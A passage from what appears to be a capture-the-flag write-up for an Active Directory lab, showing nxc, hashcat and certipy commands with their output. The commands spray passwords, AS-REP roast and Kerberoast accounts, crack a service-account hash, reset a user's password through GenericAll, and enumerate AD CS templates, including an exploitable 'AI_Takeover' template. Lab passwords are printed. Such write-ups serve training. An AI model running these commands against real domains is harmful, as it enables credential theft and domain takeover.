+LDAP        10.1.30.201     389    DC01             Key Admins                               0         Members of this group can perform administrative actions on key objects within the domain.
+LDAP        10.1.30.201     389    DC01             Enterprise Key Admins                    0         Members of this group can perform administrative actions on key objects within the forest.
+LDAP        10.1.30.201     389    DC01             DnsAdmins                                0         DNS Administrators Group
+LDAP        10.1.30.201     389    DC01             DnsUpdateProxy                           0         DNS clients who are permitted to perform dynamic updates on behalf of some other clients (such as DHCP servers).
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+- ASREPROAST on user list found
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u output.txt -p '' --asreproast asreproastOutput.txt
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)
+LDAP        10.1.30.201     389    DC01             [-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u output.txt -p 'hacksmarter123' --asreproast asreproastOutput.txt
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\Administrator:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\Guest:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\krbtgt:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\Goro:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\alt.svc:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\Yorinobu:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [-] hacksmarter.local\Hanako:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\Faraday:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             No entries found!
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+- Kerberoasting
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u 'faraday' -p 'hacksmarter123' --kerberoasting kerberoastingOutput.txt
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\faraday:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [*] Skipping disabled account: krbtgt
+LDAP        10.1.30.201     389    DC01             [*] Total of records returned 1
+LDAP        10.1.30.201     389    DC01             [*] sAMAccountName: alt.svc, memberOf: [], pwdLastSet: 2025-09-21 20:37:42.894050, lastLogon: <never>
+LDAP        10.1.30.201     389    DC01             [REDACTED]
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+##### Hash
+```bash
+[manthan@manthanbhatt Arasaka]$ cat kerberoastingOutput.txt 
+[REDACTED]
+```
+
+- Cracking the hash
+```bash
+manthan@manthanbhatt Arasaka]$ hashcat -m13100 kerberoastingOutput.txt /usr/share/wordlists/rockyou.txt 
+
+
+[REDACTED]
+```
+
+##### Creds for `alt.svc`
+```bash
+alt.svc:[REDACTED]
+```
+
+# Enum `alt.svc`
+
+- Checking shares
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc smb $target -u 'alt.svc' -p '[REDACTED]' --shares
+SMB         10.1.30.201     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.30.201     445    DC01             [+] hacksmarter.local\alt.svc:[REDACTED] 
+SMB         10.1.30.201     445    DC01             [*] Enumerated shares
+SMB         10.1.30.201     445    DC01             Share           Permissions            Remark
+SMB         10.1.30.201     445    DC01             -----           -----------            ------
+SMB         10.1.30.201     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.30.201     445    DC01             C$                                     Default share
+SMB         10.1.30.201     445    DC01             IPC$            READ                   Remote IPC
+SMB         10.1.30.201     445    DC01             NETLOGON        READ                   Logon server share 
+SMB         10.1.30.201     445    DC01             SYSVOL          READ                   Logon server share 
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+- Going for bloodhound loot
+```bash
+[manthan@manthanbhatt bloodhound-collection]$ nxc ldap $target -u 'alt.svc' -p '[REDACTED]' --bloodhound --collection ALL --dns-server $target
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\alt.svc:[REDACTED] 
+LDAP        10.1.30.201     389    DC01             Resolved collection methods: acl, adcs, container, dcom, group, localadmin, loggedon, objectprops, psremote, rdp, session, trusts
+LDAP        10.1.30.201     389    DC01             Excluded collection methods: 
+LDAP        10.1.30.201     389    DC01             Bloodhound data collection completed in 1M 6S
+LDAP        10.1.30.201     389    DC01             Collecting ADCS data (CertiHound)...
+LDAP        10.1.30.201     389    DC01             Found 34 certificate templates
+LDAP        10.1.30.201     389    DC01             Found 1 Enterprise CAs
+LDAP        10.1.30.201     389    DC01             Compressing output into /home/manthan/.nxc/logs/DC01_10.1.30.201_2026-12-02_151945_bloodhound.zip
+```
+
+![](img/01-bloodhound-altsvc-genericall.png)
+
+![](img/02-bloodhound-yorinobu-genericwrite.png)
+
+![](img/03-bloodhound-soulkiller-enroll.png)
+
+##### Changing the password of `Yorinobu` using `GenericAll` from `alt.svc`
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc smb $target -u 'alt.svc' -p '[REDACTED]' -M change-password -o USER='Yorinobu' NEWPASS='Password123!'
+SMB         10.1.30.201     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.30.201     445    DC01             [+] hacksmarter.local\alt.svc:[REDACTED] 
+CHANGE-P... 10.1.30.201     445    DC01             [+] Successfully changed password for Yorinobu
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+##### Creds for `Yorinobu`
+```bash
+Yorinobu:Password123!
+```
+
+##### Checking the Certs
+```bash
+[manthan@manthanbhatt Arasaka]$ certipy find -u 'alt.svc' -p '[REDACTED]' -dc-ip $target
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Finding certificate templates
+[*] Found 34 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 12 enabled certificate templates
+[*] Finding issuance policies
+[*] Found 14 issuance policies
+[*] Found 0 OIDs linked to templates
+[*] Retrieving CA configuration for 'hacksmarter-DC01-CA' via RRP
+[!] Failed to connect to remote registry. Service should be starting now. Trying again...
+[*] Successfully retrieved CA configuration for 'hacksmarter-DC01-CA'
+[*] Checking web enrollment for CA 'hacksmarter-DC01-CA' @ 'DC01.hacksmarter.local'
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[*] Saving text output to '20261202161347_Certipy.txt'
+[*] Wrote text output to '20261202161347_Certipy.txt'
+[*] Saving JSON output to '20261202161347_Certipy.json'
+[*] Wrote JSON output to '20261202161347_Certipy.json'
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+```bash
+[manthan@manthanbhatt Arasaka]$ cat 20261202161347_Certipy.txt 
+Certificate Authorities
+  0
+    CA Name                             : hacksmarter-DC01-CA
+    DNS Name                            : DC01.hacksmarter.local
+    Certificate Subject                 : CN=hacksmarter-DC01-CA, DC=hacksmarter, DC=local
+    Certificate Serial Number           : 1DBC9F9ECF287FB04FDE66106578611F
+    Certificate Validity Start          : 2025-09-21 15:32:14+00:00
+    Certificate Validity End            : 2030-09-21 15:42:14+00:00
+    Web Enrollment
+      HTTP
+        Enabled                         : False
+      HTTPS
+        Enabled                         : False
+    User Specified SAN                  : Disabled
+    Request Disposition                 : Issue
+    Enforce Encryption for Requests     : Enabled
+    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy
+    Permissions
+      Owner                             : HACKSMARTER.LOCAL\Administrators
+      Access Rights
+        ManageCa                        : HACKSMARTER.LOCAL\Administrators
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        ManageCertificates              : HACKSMARTER.LOCAL\Administrators
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Enroll                          : HACKSMARTER.LOCAL\Authenticated Users
+Certificate Templates
+  0
+    Template Name                       : AI_Takeover
+    Display Name                        : AI_Takeover
+    Certificate Authorities             : hacksmarter-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Client Authentication
+                                          Secure Email
+                                          Encrypting File System
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T16:16:36+00:00
+    Template Last Modified              : 2025-09-21T16:16:36+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Soulkiller.svc
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Administrator
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  1
+    Template Name                       : KerberosAuthentication
+    Display Name                        : Kerberos Authentication
+    Certificate Authorities             : hacksmarter-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDomainDns
+                                          SubjectAltRequireDns
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+                                          Server Authentication
+                                          Smart Card Logon
+                                          KDC Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Enterprise Read-only Domain Controllers
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+        Write Property AutoEnroll       : HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+  2
+    Template Name                       : OCSPResponseSigning
+    Display Name                        : OCSP Response Signing
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+                                          SubjectRequireDnsAsCn
+    Enrollment Flag                     : AddOcspNocheck
+                                          Norevocationinfoinissuedcerts
+    Extended Key Usage                  : OCSP Signing
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    RA Application Policies             : msPKI-Asymmetric-Algorithm`PZPWSTR`RSA`msPKI-Hash-Algorithm`PZPWSTR`SHA1`msPKI-Key-Security-Descriptor`PZPWSTR`D:P(A;;FA;;;BA)(A;;FA;;;SY)(A;;GR;;;S-1-5-80-3804348527-3718992918-2141599610-3686422417-2726379419)`msPKI-Key-Usage`DWORD`2`
+    Authorized Signatures Required      : 0
+    Schema Version                      : 3
+    Validity Period                     : 2 weeks
+    Renewal Period                      : 2 days
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  3
+    Template Name                       : RASAndIASServer
+    Display Name                        : RAS and IAS Server
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+                                          SubjectRequireCommonName
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+                                          Server Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\RAS and IAS Servers
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\RAS and IAS Servers
+  4
+    Template Name                       : Workstation
+    Display Name                        : Workstation Authentication
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Computers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Computers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  5
+    Template Name                       : DirectoryEmailReplication
+    Display Name                        : Directory Email Replication
+    Certificate Authorities             : hacksmarter-DC01-CA
+    Enabled                             : True
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDirectoryGuid
+                                          SubjectAltRequireDns
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Extended Key Usage                  : Directory Service Email Replication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Enterprise Read-only Domain Controllers
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+        Write Property AutoEnroll       : HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+  6
+    Template Name                       : DomainControllerAuthentication
+    Display Name                        : Domain Controller Authentication
+    Certificate Authorities             : hacksmarter-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+                                          Server Authentication
+                                          Smart Card Logon
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Enterprise Read-only Domain Controllers
+                                          HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+        Write Property AutoEnroll       : HACKSMARTER.LOCAL\Domain Controllers
+                                          HACKSMARTER.LOCAL\Enterprise Domain Controllers
+  7
+    Template Name                       : KeyRecoveryAgent
+    Display Name                        : Key Recovery Agent
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PendAllRequests
+                                          PublishToKraContainer
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Key Recovery Agent
+    Requires Manager Approval           : True
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  8
+    Template Name                       : CAExchange
+    Display Name                        : CA Exchange
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+    Extended Key Usage                  : Private Key Archival
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 1 week
+    Renewal Period                      : 1 day
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  9
+    Template Name                       : CrossCA
+    Display Name                        : Cross Certification Authority
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : True
+    Any Purpose                         : True
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : PublishToDs
+    Private Key Flag                    : ExportableKey
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    RA Application Policies             : Qualified Subordination
+    Authorized Signatures Required      : 1
+    Schema Version                      : 2
+    Validity Period                     : 5 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  10
+    Template Name                       : ExchangeUserSignature
+    Display Name                        : Exchange Signature Only
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Extended Key Usage                  : Secure Email
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  11
+    Template Name                       : ExchangeUser
+    Display Name                        : Exchange User
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Secure Email
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  12
+    Template Name                       : CEPEncryption
+    Display Name                        : CEP Encryption
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : True
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Extended Key Usage                  : Certificate Request Agent
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
